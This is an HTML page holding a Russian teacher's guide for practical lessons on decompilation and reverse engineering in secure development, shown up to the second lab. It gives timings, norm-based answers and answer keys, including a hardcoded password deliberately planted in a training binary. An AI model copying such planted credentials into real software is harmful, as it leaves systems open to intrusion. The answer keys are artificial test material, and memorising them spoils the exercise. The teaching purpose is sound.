@@ -1,0 +1,600 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Методичка преподавателя к практике | Декомпиляция и реверс-инжиниринг | Виталий Пиков</title>
+<meta name="description" content="Как вести три практики дня: тайминг, вопросы группе, типичные ошибки, ответы и разбор восьми лабораторных, запасной план и связь практики с контрольным тестом.">
+<link rel="canonical" href="https://reverse.pikov.expert/materials/teacher-guide.html">
+<meta property="og:type" content="article"><meta property="og:locale" content="ru_RU">
+<meta property="og:title" content="Методичка преподавателя к практике | Декомпиляция и реверс-инжиниринг | Виталий Пиков"><meta property="og:description" content="Как вести три практики дня: тайминг, вопросы группе, типичные ошибки, ответы и разбор восьми лабораторных, запасной план и связь практики с контрольным тестом.">
+<meta property="og:site_name" content="Виталий Пиков"><meta property="og:url" content="https://reverse.pikov.expert/materials/teacher-guide.html">
+<script type="application/ld+json">{"@context": "https://schema.org", "@type": "CreativeWork", "name": "Методичка преподавателя к практике | Декомпиляция и реверс-инжиниринг | Виталий Пиков", "description": "Как вести три практики дня: тайминг, вопросы группе, типичные ошибки, ответы и разбор восьми лабораторных, запасной план и связь практики с контрольным тестом.", "inLanguage": "ru", "url": "https://reverse.pikov.expert/materials/teacher-guide.html", "author": {"@type": "Person", "name": "Виталий Пиков", "url": "https://pikov.expert/"}, "isPartOf": {"@type": "Course", "name": "Декомпиляция и реверс-инжиниринг в безопасной разработке", "url": "https://reverse.pikov.expert/", "provider": {"@type": "Person", "name": "Виталий Пиков", "url": "https://pikov.expert/"}}}</script>
+<script>
+(function () {
+  const root = document.documentElement;
+  const key = 'report-theme-choice';
+  // Ночь (20:00-07:00 по часам компьютера) – тёмная тема по умолчанию; ручной выбор действует до ближайшей смены.
+  const themeNight = () => { const h = new Date().getHours(); return h >= 20 || h < 7; };
+  const themeUntil = () => { const n = new Date(), b = new Date(n), h = n.getHours(); if (h >= 20) { b.setDate(b.getDate() + 1); b.setHours(7, 0, 0, 0); } else if (h < 7) b.setHours(7, 0, 0, 0); else b.setHours(20, 0, 0, 0); return b.getTime(); };
+  const themeValid = c => !!c && c.v === 2 && (c.theme === 'dark' || c.theme === 'light') && c.until > Date.now() && c.until <= themeUntil();
+  let manualChoice = null, boundaryTimer, unsaved = false;
+  function restore() {
+    if (unsaved && themeValid(manualChoice)) return;
+    unsaved = false;
+    try {
+      const saved = JSON.parse(localStorage.getItem(key));
+      if (themeValid(saved)) manualChoice = saved;
+      else if (!themeValid(manualChoice)) manualChoice = null;
+    } catch (_) { /* хранилище недоступно: выбор живёт только в этой вкладке */ }
+  }
+  function paint() {
+    const theme = themeValid(manualChoice) ? manualChoice.theme : (themeNight() ? 'dark' : 'light');
+    const dark = theme === 'dark';
+    root.dataset.theme = theme;
+    const button = document.getElementById('theme-toggle');
+    if (!button) return;
+    const label = dark ? 'Включить светлую тему' : 'Включить тёмную тему';
+    button.title = label;
+    button.setAttribute('aria-label', label);
+    button.querySelector('.ico').textContent = dark ? '\u2600' : '\u263E';
+    button.querySelector('.lbl').textContent = dark ? 'Светлая тема' : 'Тёмная тема';
+  }
+  function refresh() {
+    restore();
+    paint();
+    clearTimeout(boundaryTimer);
+    boundaryTimer = setTimeout(refresh, Math.max(0, themeUntil() - Date.now()));
+  }
+  refresh();
+  document.addEventListener('DOMContentLoaded', () => {
+    const bar = document.querySelector('nav.doc-route');
+    const measure = () => root.style.setProperty('--route-height', bar.offsetHeight + 'px');
+    measure();
+    if (window.ResizeObserver) new ResizeObserver(measure).observe(bar);
+    paint();
+    document.getElementById('theme-toggle').addEventListener('click', () => {
+      manualChoice = {v: 2, theme: root.dataset.theme === 'dark' ? 'light' : 'dark', until: themeUntil()};
+      paint();
+      try { localStorage.setItem(key, JSON.stringify(manualChoice)); unsaved = false; } catch (_) { unsaved = true; }
+    });
+  });
+  window.addEventListener('storage', e => { if (e.key === key || e.key === null) refresh(); });
+  window.addEventListener('pageshow', refresh);
+  document.addEventListener('visibilitychange', () => { if (!document.hidden) refresh(); });
+  // Свёрнутые блоки печатаются раскрытыми.
+  let closed = [];
+  window.addEventListener('beforeprint', () => { closed = [...document.querySelectorAll('details:not([open])')]; closed.forEach(d => { d.open = true; }); });
+  window.addEventListener('afterprint', () => { closed.forEach(d => { d.open = false; }); closed = []; });
+})();
+</script>
+<style>
+:root {
+  --bg: #f6f7f9; --panel: #ffffff; --ink: #1d2433; --muted: #5b6475; --line: #dde1e8;
+  --accent: #c8102e; --accent-soft: #fbe9ec; --code-bg: #eef1f5; --link: #0b5cad;
+  --norm-bg: #e3eefb; --norm-ink: #0d3b6e; --norm-line: #2f6db3;
+  --ech-bg: #fdf0dc; --ech-ink: #6b3a00; --ech-line: #c27a12;
+  --sci-bg: #e6f4ec; --sci-ink: #134d2e; --sci-line: #2e8a57;
+  --auth-bg: #eeeaf8; --auth-ink: #3d2d73; --auth-line: #6b56b8;
+  --lead-bg: #fff6f7;
+}
+@media (prefers-color-scheme: dark) {
+  :root:not([data-theme="light"]) {
+    --bg: #12151b; --panel: #1b2029; --ink: #e6e9ef; --muted: #a3abba; --line: #2c3340;
+    --accent: #ff5a6e; --accent-soft: #3a1f25; --code-bg: #232a35; --link: #7db7ff;
+    --norm-bg: #1c2f47; --norm-ink: #cfe3ff; --norm-line: #6ea8ec;
+    --ech-bg: #3a2a12; --ech-ink: #ffdcaa; --ech-line: #e0a347;
+    --sci-bg: #17331f; --sci-ink: #c8f0d6; --sci-line: #5fc28a;
+    --auth-bg: #2a2342; --auth-ink: #ddd3ff; --auth-line: #a593f0;
+    --lead-bg: #241a1d;
+  }
+}
+:root[data-theme="dark"] {
+  --bg: #12151b; --panel: #1b2029; --ink: #e6e9ef; --muted: #a3abba; --line: #2c3340;
+  --accent: #ff5a6e; --accent-soft: #3a1f25; --code-bg: #232a35; --link: #7db7ff;
+  --norm-bg: #1c2f47; --norm-ink: #cfe3ff; --norm-line: #6ea8ec;
+  --ech-bg: #3a2a12; --ech-ink: #ffdcaa; --ech-line: #e0a347;
+  --sci-bg: #17331f; --sci-ink: #c8f0d6; --sci-line: #5fc28a;
+  --auth-bg: #2a2342; --auth-ink: #ddd3ff; --auth-line: #a593f0;
+  --lead-bg: #241a1d;
+}
+* { box-sizing: border-box; }
+html, body { margin: 0; background: var(--bg); color: var(--ink); }
+body { font: 16px/1.6 "Segoe UI", system-ui, -apple-system, sans-serif; }
+main { max-width: 920px; margin: 0 auto; padding: 26px 16px 64px; }
+h1 { font-size: 1.85rem; line-height: 1.25; margin: 0 0 .25rem; }
+h1 + p { color: var(--muted); margin-top: .25rem; }
+h2 { font-size: 1.3rem; margin: 2.2rem 0 .8rem; padding-top: .4rem; border-top: 3px solid var(--accent); }
+h3 { font-size: 1.08rem; margin: 1.6rem 0 .5rem; }
+h4 { font-size: 1rem; margin: 1.1rem 0 .35rem; }
+p, li { max-width: 80ch; }
+h1, h2, h3, h4, p, li, a, blockquote { overflow-wrap: anywhere; }
+td, th, td code, td a { overflow-wrap: break-word; }
+table.gloss td:first-child { width: 22%; font-weight: 600; }
+table.plan td:first-child { width: 2.5em; } table.plan td:nth-child(2) { width: 8.5em; } table.plan td:nth-child(3) { width: 34%; }
+li { margin: .35rem 0; }
+a { color: var(--link); text-underline-offset: 3px; }
+a:focus-visible { outline: 3px solid var(--accent); outline-offset: 2px; }
+code, pre, .mono { font-family: Consolas, "Cascadia Mono", monospace; }
+code { background: var(--code-bg); padding: .08em .35em; border-radius: 4px; font-size: .92em; }
+pre { background: var(--code-bg); padding: 12px 14px; border-radius: 8px; overflow-x: auto; font-size: .88rem; line-height: 1.45; }
+pre code { background: none; padding: 0; overflow-wrap: normal; }
+.table-wrap { overflow-x: auto; background: var(--panel); border: 1px solid var(--line); border-radius: 10px; margin: 1rem 0 1.3rem; }
+table { border-collapse: collapse; width: 100%; }
+th, td { text-align: left; vertical-align: top; padding: 9px 12px; border-bottom: 1px solid var(--line); }
+th { background: var(--accent-soft); font-weight: 600; }
+tr:last-child td { border-bottom: 0; }
+.hash { font-family: Consolas, "Cascadia Mono", monospace; font-size: .86em; word-break: break-all; overflow-wrap: anywhere; }
+details { margin: .8rem 0; } summary { cursor: pointer; font-weight: 600; } summary:focus-visible { outline: 3px solid var(--accent); outline-offset: 2px; }
+dl.faq dt { font-weight: 650; margin-top: .9rem; } dl.faq dd { margin: .2rem 0 .4rem 0; }
+td.hex, td .hex { font-family: Consolas, "Cascadia Mono", monospace; white-space: nowrap; }
+ul, ol { padding-left: 1.3rem; }
+.lead { background: var(--lead-bg); border: 1px solid var(--line); border-left: 5px solid var(--accent); border-radius: 10px; padding: 14px 18px; margin: 1.2rem 0; }
+.lead p { max-width: none; }
+.formula { font-size: 1.12rem; font-weight: 650; color: var(--ink); }
+.note { color: var(--muted); font-size: .94rem; }
+.box { background: var(--panel); border: 1px solid var(--line); border-radius: 10px; padding: 12px 16px; margin: 1rem 0; }
+.box > :first-child { margin-top: 0; } .box > :last-child { margin-bottom: 0; }
+/* Метки источников: цвет текста только парным токеном к фону */
+.tag { display: inline-block; font-size: .78rem; font-weight: 650; line-height: 1.3; padding: 2px 8px; border-radius: 999px; margin-right: 6px; vertical-align: 1px; white-space: nowrap; }
+.t-norm { background: var(--norm-bg); color: var(--norm-ink); }
+.t-ech { background: var(--ech-bg); color: var(--ech-ink); white-space: normal; }
+.t-sci { background: var(--sci-bg); color: var(--sci-ink); }
+.t-auth { background: var(--auth-bg); color: var(--auth-ink); }
+.t-doc { background: var(--code-bg); color: var(--ink); }
+blockquote.doc { border-left-color: var(--muted); }
+blockquote.q { margin: .9rem 0; padding: 10px 16px; background: var(--panel); border: 1px solid var(--line); border-left: 5px solid var(--norm-line); border-radius: 8px; }
+blockquote.q p { margin: .35rem 0; max-width: none; }
+blockquote.q footer { font-size: .9rem; color: var(--muted); margin-top: .4rem; }
+blockquote.norm { border-left-color: var(--norm-line); }
+blockquote.ech { border-left-color: var(--ech-line); }
+blockquote.sci { border-left-color: var(--sci-line); }
+blockquote.auth { border-left-color: var(--auth-line); }
+.arg { border: 1px solid var(--line); border-radius: 10px; padding: 4px 16px 10px; margin: 1rem 0 1.2rem; background: var(--panel); }
+.arg > h3 { margin-top: .8rem; }
+.check { list-style: none; padding-left: 0; }
+.check > li { position: relative; padding-left: 2rem; margin: .7rem 0; max-width: none; }
+.check > li::before { content: ""; position: absolute; left: 0; top: .25rem; width: 1.1rem; height: 1.1rem; border: 2px solid var(--muted); border-radius: 3px; }
+.lab { border: 1px solid var(--line); border-radius: 10px; padding: 2px 16px 10px; margin: 1rem 0; background: var(--panel); }
+.lab h3 { margin-top: .9rem; }
+.lab dl { margin: .4rem 0; }
+.lab dt { font-weight: 650; margin-top: .5rem; }
+.lab dd { margin: .1rem 0 .2rem 0; }
+.ans { background: var(--code-bg); border-radius: 8px; padding: 8px 12px; }
+.toc { background: var(--panel); border: 1px solid var(--line); border-radius: 10px; padding: 14px 16px; margin: 1.4rem 0; font-size: .95rem; }
+.toc-title { font-weight: 600; margin-bottom: .4rem; }
+.toc ol { margin: 0; padding-left: 0; list-style: none; }
+.toc ol ol { padding-left: 1rem; }
+.toc li { margin: .2rem 0; max-width: none; }
+.toc a { text-decoration: none; }
+.toc a:hover { text-decoration: underline; }
+.to-toc { position: fixed; right: 16px; bottom: 16px; padding: 8px 12px; border-radius: 18px; font-size: .85rem; background: var(--panel); color: var(--link); border: 1px solid var(--line); text-decoration: none; box-shadow: 0 2px 8px rgba(0,0,0,.12); }
+.to-toc:focus-visible { outline: 3px solid var(--accent); outline-offset: 2px; }
+h2[id], h3[id], h4[id] { scroll-margin-top: var(--route-height, 66px); }
+.doc-route { box-sizing: border-box; display: flex; align-items: center; flex-wrap: wrap; gap: 5px 20px; padding: 10px 16px; min-height: 58px; max-width: 920px; margin: 0 auto; font: 500 15px/1.3 "Segoe UI", system-ui, sans-serif; color: var(--ink); border-bottom: 1px solid var(--line); }
+.doc-route a { display: inline-flex; align-items: center; min-height: 36px; color: var(--link); text-decoration-thickness: 1px; }
+.doc-route .brand-back { font-weight: 700; color: var(--ink); text-decoration: none; }
+.doc-route a:hover { text-decoration: underline; }
+.doc-route a:focus-visible { outline: 2px solid currentColor; outline-offset: 3px; }
+@media screen {
+  :root[data-theme="dark"] { color-scheme: dark; --line: #495361; --muted: #bdc7d6; }
+  :root[data-theme="light"] { color-scheme: light; --line: #c5ccd6; --muted: #4e5969; }
+  html { scroll-padding-top: var(--route-height, 66px); }
+  nav.doc-route { position: sticky; z-index: 5; top: 0; background: var(--bg); }
+  .theme-toggle { display: inline-flex; align-items: center; justify-content: center; gap: 8px; min-height: 44px; margin-left: auto; padding: 8px 14px; white-space: nowrap; cursor: pointer; border-radius: 24px; border: 1px solid var(--muted); background: var(--panel); color: var(--ink); font: 600 15px/1.3 "Segoe UI", system-ui, sans-serif; }
+  .theme-toggle:hover { background: var(--accent-soft); border-color: var(--accent); }
+  .theme-toggle .ico { font-size: 1.15rem; line-height: 1; }
+  @media (max-width: 460px) { nav.doc-route { font-size: 14px; gap: 2px 12px; padding: 6px 10px; } .theme-toggle { gap: 5px; padding: 6px 10px; font-size: 14px; } }
+  @media (min-width: 1560px) {
+    main, .doc-route { width: min(100% - 398px, 1080px); max-width: none; margin-left: max(318px, 50% - 540px); margin-right: auto; }
+    .toc { position: fixed; left: 16px; top: 16px; width: 280px; max-height: calc(100vh - 32px); overflow-y: auto; margin: 0; }
+    .to-toc { display: none; }
+  }
+}
+.theme-toggle:focus-visible { outline: 3px solid var(--accent); outline-offset: 2px; }
+@media (max-width: 600px) { h1 { font-size: 1.45rem; } th, td { padding: 8px 9px; } td a { overflow-wrap: anywhere; } }
+@media screen and (max-width: 600px) {
+  table.gloss, table.gloss tbody, table.gloss tr, table.gloss td { display: block; width: auto !important; }
+  table.gloss thead { display: none; }
+  table.gloss tr { border-bottom: 1px solid var(--line); }
+  table.gloss td { border-bottom: 0; }
+  table.gloss td:first-child { background: var(--accent-soft); }
+}
+@media print {
+  @page { size: A4; margin: 14mm 13mm 16mm; }
+  :root, :root[data-theme="dark"], :root[data-theme="light"] {
+    --bg: #ffffff; --panel: #ffffff; --ink: #102934; --muted: #465864; --line: #bfccce;
+    --accent: #00655b; --accent-soft: #e6f3f1; --code-bg: #eef1f5; --link: #004d6e;
+    --norm-bg: #e3eefb; --norm-ink: #0d3b6e; --norm-line: #2f6db3;
+    --ech-bg: #fdf0dc; --ech-ink: #6b3a00; --ech-line: #c27a12;
+    --sci-bg: #e6f4ec; --sci-ink: #134d2e; --sci-line: #2e8a57;
+    --auth-bg: #eeeaf8; --auth-ink: #3d2d73; --auth-line: #6b56b8;
+    --lead-bg: #f3faf9; color-scheme: light;
+  }
+  html, body { background: #fff !important; font: 10.2pt/1.38 "Segoe UI", Arial, sans-serif; }
+  main { max-width: none; padding: 0; }
+  p, li { max-width: none; }
+  .doc-route, .theme-toggle, .toc, .to-toc { display: none !important; }
+  h1 { font-size: 17pt; } h2 { font-size: 14pt; margin-top: 6mm; } h3 { font-size: 11.5pt; margin: 4mm 0 2mm; } h4 { font-size: 10.5pt; }
+  h1, h2, h3, h4 { break-after: avoid; page-break-after: avoid; break-inside: avoid; }
+  h2::after, h3::after, h4::after { content: ""; display: block; height: 110px; margin-bottom: -110px; }
+  li, tr, blockquote, .lab dt, pre, .tag { break-inside: avoid; page-break-inside: avoid; }
+  .lab dt { break-after: avoid; page-break-after: avoid; }
+  .lab dt::after { content: ""; display: block; height: 60px; margin-bottom: -60px; }
+  .lab dd { orphans: 3; widows: 3; }
+  .arg, .lab, .box, .lead { break-inside: auto; }
+  thead { display: table-header-group; }
+  .table-wrap { overflow: visible; border-radius: 0; }
+  th, td { padding: 1.4mm 1.8mm; }
+  pre { white-space: pre-wrap; font-size: 8.6pt; }
+  a { color: var(--link); }
+  .print-url::after { content: " (" attr(href) ")"; font-size: .85em; color: var(--muted); }
+}
+</style>
+<script>
+if(location.protocol==='https:' && location.hostname==='reverse.pikov.expert'){
+(function(m,e,t,r,i,k,a){m[i]=m[i]||function(){(m[i].a=m[i].a||[]).push(arguments)};m[i].l=1*new Date();k=e.createElement(t);a=e.getElementsByTagName(t)[0];k.async=1;k.src=r;a.parentNode.insertBefore(k,a)})(window,document,'script','https://mc.yandex.ru/metrika/tag.js','ym');
+ym(109116119, 'init', {clickmap:true,trackLinks:true,accurateTrackBounce:true,webvisor:false});
+}
+</script>
+</head>
+<body><nav class="doc-route" aria-label="Навигация по курсу"><a class="brand-back" href="https://pikov.expert/">pikov.expert</a><a href="../index.html">К занятию</a><a href="../practice.html">Практика</a><a href="../test.html">Тест</a><a href="handout.html">Раздатка</a><button type="button" id="theme-toggle" class="theme-toggle" aria-label="Включить тёмную тему"><span class="ico" aria-hidden="true">&#9790;</span><span class="lbl">Тёмная тема</span></button></nav>
+<main>
+<h1>Методичка преподавателя к практике: декомпиляция и реверс-инжиниринг в безопасной разработке</h1>
+<p>Три практических занятия по 90 минут, восемь лабораторных и контрольный тест · автор В.&nbsp;А.&nbsp;Пиков</p>
+<div class="lead">
+<p class="formula">Разрешено – дорого – лаборатории не рекомендуют – РБПО делает ненужным.</p>
+<p>Практика не учит реверсу. Слушатели смотрят, что умеют инструменты и сколько стоит такая работа, и каждый раз возвращаются к вопросу: что должно было поймать это раньше – в исходном тексте, в сборке, в поставке. Преподаватель не выдаёт себя за специалиста по реверсу: его задача – показать, что видно в готовом файле, и объяснить, почему процесс разработки на реверсе не строят.</p>
+<p>Лабораторные 1–6 заканчиваются блоком «Вывод для РБПО» (как встроить проверку в процесс, чтобы реверс не понадобился). Лабораторные 7–8 – блоком «Почему это не путь для разработчика». Доводы с цитатами и нормами собраны в раздаточном материале, раздел 2 (<a href="handout.html#why">handout.html</a>).</p>
+</div>
+<nav aria-label="Оглавление" class="toc" id="toc"><div class="toc-title">Оглавление</div><ol><li><a href="#prep">1. Подготовка</a></li><li><a href="#faq">2. Если спросят «зачем этот день»</a></li><li><a href="#p1">3. Практика 1 «Читаем бинарный файл» (лабораторные 1–3)</a><ol><li><a href="#p1-time">3.1. Тайминг и порядок</a></li><li><a href="#lab1">3.2. Лабораторная 1. Сигнатуры форматов</a></li><li><a href="#lab2">3.3. Лабораторная 2. Строки в бинарном файле</a></li><li><a href="#lab3">3.4. Лабораторная 3. Заголовок ELF и защитные флаги</a></li></ol></li><li><a href="#p2">4. Практика 2 «Сборка и происхождение» (лабораторные 4–6)</a><ol><li><a href="#p2-time">4.1. Тайминг и порядок</a></li><li><a href="#lab4">4.2. Лабораторная 4. Две сборки – разные хеши</a></li><li><a href="#lab5">4.3. Лабораторная 5. Журнал контролируемой сборки</a></li><li><a href="#lab6">4.4. Лабораторная 6. Контрольные суммы поставки</a></li></ol></li><li><a href="#p3">5. Практика 3 «Восстановленный код» и контрольный тест (лабораторные 7–8)</a><ol><li><a href="#p3-time">5.1. Тайминг и порядок</a></li><li><a href="#lab7">5.2. Лабораторная 7. Оптимизация убрала очистку памяти</a></li><li><a href="#lab8">5.3. Лабораторная 8. Скрытое условие входа</a></li></ol></li><li><a href="#test">6. Как связать практику с тестом</a></li><li><a href="#fallback">7. Запасной план</a></li><li><a href="#sources">8. Источники</a><ol><li><a href="#src-norm">Нормативные документы</a></li><li><a href="#src-ech">Материалы курса Учебного центра «Эшелон»</a></li><li><a href="#src-sci">Научные публикации</a></li><li><a href="#src-tools">Документация, инструменты и учебные данные</a></li></ol></li></ol></nav>
+
+<h2 id="prep">1. Подготовка</h2>
+<ul>
+<li>Открыть страницу практики с сайта и, на случай сбоя сети, локальную копию сайта: страница практики и файл данных <code>assets/labdata.js</code> лежат рядом, внешних библиотек нет, учебные файлы разбираются в браузере и никуда не отправляются. На сайте страница дополнительно загружает счётчик посещений Яндекс Метрики; в локальной копии он не запускается.</li>
+<li>Проверить в учебном браузере: страница открывается, хеши в лабораторной 4 считаются, листинги лабораторных 7–8 видны. Эталонные значения – в этой методичке.</li>
+<li>Держать открытыми раздаточный материал (<a href="handout.html">handout.html</a>) и этот документ. Слушателям дать ссылку на раздатку в начале первой практики: там условия всех лабораторных и выписки норм.</li>
+<li>Договориться о сдаче: ответы набираются на странице и отправляются в чат курса текстом, в начале – номер группы или фамилия. Скачивать файлы не требуется.</li>
+<li>Формат работы: пары или группы по три человека; кто работает один, выполняет всё сам. На разбор вызывать две-три группы, а не всех подряд.</li>
+</ul>
+
+<h2 id="faq">2. Если спросят «зачем этот день»</h2>
+<p>Вопрос ожидаем: если реверс не путь разработчика, зачем ему целый день. Короткие ответы с опорой на нормы:</p>
+<dl class="faq">
+<dt>«Так реверс запрещён?»</dt>
+<dd>Нет. Нормы его допускают: приказ № 76 разрешает добирать обратной разработкой сведения о заимствованных компонентах (п. 12.2), Методика включает восстановленный код в экспертизу кода (п. 4.4). Но это крайняя и дорогая мера испытательных лабораторий, и РБПО делает её ненужной. Такого запрета в нормах нет – так и отвечать.</dd>
+<dt>«Зачем тогда этот день?»</dt>
+<dd>Чтобы знать возможности инструментов (что увидит лаборатория или атакующий в вашем файле), уметь доказательно объяснить руководству и заказчику, почему процесс не строят на реверсе, и знать, что делать вместо: исходные тексты по договору, замена компонента, сборка всего из исходных текстов, контроль предсобранного ПО, повторяемая и контролируемая сборка, композиционный анализ.</dd>
+<dt>«Поставщик не даёт исходные тексты. Может, декомпилируем?»</dt>
+<dd>Сначала посчитать цену: процедура дорогая, и лаборатория её, как правило, не рекомендует (по материалам курса Учебного центра «Эшелон», пересказ). По опыту подготовки к сертификации лаборатории советуют заменить компонент или написать функцию самим – обычно это дешевле. Затем пороги Методики: суммарный объём исходных кодов механизмов, препятствующих динамическому анализу, и защищённых ими модулей больше 10 000 строк (п. 4.3.1, с. 25); суммарный объём байт-кода или машинного кода, полученного модификацией при сборке помимо стандартных средств систем программирования (компилятора, компоновщика), больше 10 000 инструкций (п. 3.1, ПОД.1, усиление 1, с. 9; применяется на уровнях контроля 5 и 4). Затем право – ГК РФ, ст. 1280, п. 3: правомерный владелец экземпляра может декомпилировать программу без согласия правообладателя только ради взаимодействия независимо разработанной им программы с другими программами, которые могут взаимодействовать с декомпилируемой, и при трёх условиях того же пункта (пересказ): нужная для взаимодействия информация ранее не была доступна этому лицу из других источников; декомпилируют только части, необходимые для взаимодействия; полученные сведения используют только для взаимодействия, не передают другим лицам без такой необходимости и не применяют для разработки существенно схожей программы или иного нарушения исключительного права.</dd>
+<dt>«ГОСТ Р 56939-2016 же рекомендовал декомпилировать»</dt>
+<dd>Рекомендовал – «если это возможно» (примечания к пп. 5.3.3.4 и 5.3.3.5). ГОСТ Р 56939-2024 введён взамен; слова «декомпиляция» в нём нет, есть контроль предсобранного ПО (п. 5.17.2.4). Сравнение редакций – вывод автора.</dd>
+<dt>«Чем проверка своей сборки отличается от реверса?»</dt>
+<dd>Проверка своей сборки – сигнатуры, флаги защиты, хеши, повторяемость, журнал сборки – это контроль сборки и поставки с опорой на ГОСТ Р 56939-2024 и Методику. Прямо стандарт требует журналировать сборку (п. 5.13.2.4), контролировать предсобранное ПО (п. 5.17.2.4) и обеспечивать повторяемость сборки, если применимо (п. 5.13.2.6); проверка защищённости бинарных файлов названа среди возможных проверок (примечание к п. 5.19.2.1). Контрольные суммы поставки по нормам тоже обязательны: формуляр содержит контрольные суммы дистрибутива и исполняемых файлов (приказ № 76, п. 16.1), лаборатория сверяет их по ГОСТ 34.11-2012 (Методика, ПОД.2, с. 13; уровни контроля 6, 5 и 4). Конкретные способы – проверка сигнатур, сравнение хешей двух своих сборок, разбор флагов в готовом файле – выбор автора. Реверс – восстановление логики программы по машинному коду. Первое нужно каждой команде, второе – узкой группе специалистов.</dd>
+</dl>
+
+<h2 id="p1">3. Практика 1 «Читаем бинарный файл» (лабораторные 1–3)</h2>
+<h3 id="p1-time">3.1. Тайминг и порядок</h3>
+<div class="table-wrap"><table>
+<thead><tr><th>Минуты</th><th>Что происходит</th></tr></thead>
+<tbody>
+<tr><td>0–10</td><td>Тезис дня одной фразой и рамка практики: смотрим, что видно в готовом файле без исходных текстов, и каждый раз спрашиваем, что должно было поймать это раньше. Как устроена страница, как сдавать ответы</td></tr>
+<tr><td>10–30</td><td>Лабораторная 1 «Сигнатуры форматов», разбор</td></tr>
+<tr><td>30–55</td><td>Лабораторная 2 «Строки в бинарном файле», разбор</td></tr>
+<tr><td>55–80</td><td>Лабораторная 3 «Заголовок ELF и защитные флаги», разбор</td></tr>
+<tr><td>80–90</td><td>Итог: что из найденного ловит конвейер по исходным текстам и сборке (чек-лист раздатки, пункты 3, 7, 8)</td></tr>
+</tbody></table></div>
+<p>Вопросы группе в начале: в каком виде к вам приходят сторонние компоненты – исходными текстами, пакетами, готовыми библиотеками? Кто у вас знает, что лежит в каталоге <code>vendor</code> или <code>lib</code>?</p>
+
+<h3 id="lab1">3.2. Лабораторная 1. Сигнатуры форматов</h3>
+<p>Номера образцов – как во встроенных данных страницы; при другом порядке сверяйтесь по первым байтам.</p>
+<div class="table-wrap"><table>
+<thead><tr><th>№</th><th>Первые 8 байт</th><th>Формат</th></tr></thead>
+<tbody><tr><td>1</td><td class="hex">89 50 4E 47 0D 0A 1A 0A</td><td>PNG (изображение)</td></tr><tr><td>2</td><td class="hex">7F 45 4C 46 02 01 01 00</td><td>ELF, 64 бита, тип EXEC – исполняемый файл Linux (учебная сборка echo без защит)</td></tr><tr><td>3</td><td class="hex">2F 2A 20 D0 A3 D1 87 D0</td><td>Исходный текст на C (UTF-8): начинается с комментария <code>/*</code></td></tr><tr><td>4</td><td class="hex">50 4B 03 04 14 00 00 00</td><td>ZIP-архив (внутри <code>readme.txt</code>)</td></tr><tr><td>5</td><td class="hex">4D 5A 90 00 03 00 00 00</td><td>PE: «MZ», по смещению 0x3C – адрес подписи «PE» (заголовок составлен для занятия)</td></tr><tr><td>6</td><td class="hex">CA FE BA BE 00 00 00 41</td><td>Файл класса Java (CAFEBABE; составлен для занятия)</td></tr><tr><td>7</td><td class="hex">21 3C 61 72 63 68 3E 0A</td><td>Архив ar – статическая библиотека <code>libcrc.a</code>, внутри объектный файл</td></tr><tr><td>8</td><td class="hex">25 50 44 46 2D 31 2E 37</td><td>PDF версии 1.7</td></tr></tbody></table></div>
+<p>«Папка исходников»:</p>
+<div class="table-wrap"><table>
+<thead><tr><th>Файл</th><th>Первые 4 байта</th><th>Что это</th></tr></thead>
+<tbody><tr><td><code>auth.c</code></td><td class="hex">2F 2A 20 D0</td><td>текст</td></tr><tr><td><code>build.sh</code></td><td class="hex">23 21 2F 62</td><td>текст</td></tr><tr><td><code>crc.c</code></td><td class="hex">7F 45 4C 46</td><td><strong>ELF, тип REL (1) – объектный файл</strong>: скомпилированный <code>crc.c</code>, машинный код под именем исходного текста</td></tr><tr><td><code>echo.c</code></td><td class="hex">2F 2A 20 D0</td><td>текст</td></tr><tr><td><code>version.c</code></td><td class="hex">2F 2A 20 D0</td><td>текст</td></tr><tr><td><code>wipe.c</code></td><td class="hex">2F 2A 20 D0</td><td>текст</td></tr></tbody></table></div>
+<p>Тот же машинный код упакован в статическую библиотеку образца 7. <span class="tag t-auth">Вывод автора</span>Объектный файл в каталоге исходников – повод проверить его по целям контролируемой сборки (Методика, ПОД.2, с. 12). Из папки установлен только факт: под именем исходного текста лежит машинный код. Участвует ли файл в сборке, откуда он взялся и проходил ли анализ, выясняют у разработчика и по журналу сборки. По ГОСТ Р 56939-2024 такой файл выявляют и идентифицируют по свойствам и контрольным суммам (пп. 5.17.2.4, 5.17.3.4).</p>
+<p><strong>Вопросы группе.</strong> Почему расширение – не доказательство? Какие файлы в вашем репозитории законно двоичные (картинки, тестовые данные) и как отличить их от машинного кода? Что делать с найденным объектным файлом: собрать из исходников, удалить или оформить как предсобранный компонент?</p>
+<p><strong>Типичные ошибки.</strong> Определяют формат по расширению. Путают «MZ» (PE) и «PK» (ZIP). Считают архив ar текстовым, потому что начало <code>!&lt;arch&gt;</code> читается. Считают объектный файл безопасным, «раз он не запускается»: он компонуется в продукт и несёт машинный код.</p>
+<p><strong>Вывод для РБПО.</strong> Проверка сигнатур ставится в конвейер. Пример из научной работы: в атаке на XZ Utils закладка пришла в том числе через двоичные тестовые файлы (Hamer et al., 2026, <a href="https://doi.org/10.1145/3744916.3773194" rel="noreferrer noopener" target="_blank">doi.org/10.1145/3744916.3773194</a>).</p>
+
+<h3 id="lab2">3.3. Лабораторная 2. Строки в бинарном файле</h3>
+<p>Файл <code>auth</code>: 14472 байт, SHA-256 <span class="hash">a8b80c8f4d360cb5b907b29d2229fe01ca377de49c332aff7fd4ef5e64f13edb</span>. Собран <code>gcc -O2 -s</code>: обычной таблицы символов <code>.symtab</code> нет (динамическая <code>.dynsym</code> для загрузчика осталась), но строки секции <code>.rodata</code> на месте.</p>
+<div class="table-wrap"><table>
+<thead><tr><th>Что найти</th><th>Ответ</th><th>Смещение в файле</th></tr></thead>
+<tbody>
+<tr><td>Зашитый пароль</td><td><code>Adm1n-Lab-2026</code></td><td class="hex">0x200a</td></tr>
+<tr><td>Адрес обновления</td><td><code>https://updates.example.org/agent/check</code></td><td class="hex">0x2088</td></tr>
+<tr><td>Версия учебной библиотеки</td><td><code>libtinyparse 2.4.1</code>, ответ – 2.4.1</td><td class="hex">0x2023</td></tr>
+</tbody></table></div>
+<p>Попутно видны <code>admin</code> (0x2004) и <code>svc_maint</code> (0x2019) – подсказка к лабораторной 8, а также строка компилятора <code>GCC: (Ubuntu 13.3.0-6ubuntu2~24.04.1) 13.3.0</code> (0x3010) и импорт <code>__printf_chk</code> – след <code>_FORTIFY_SOURCE</code>.</p>
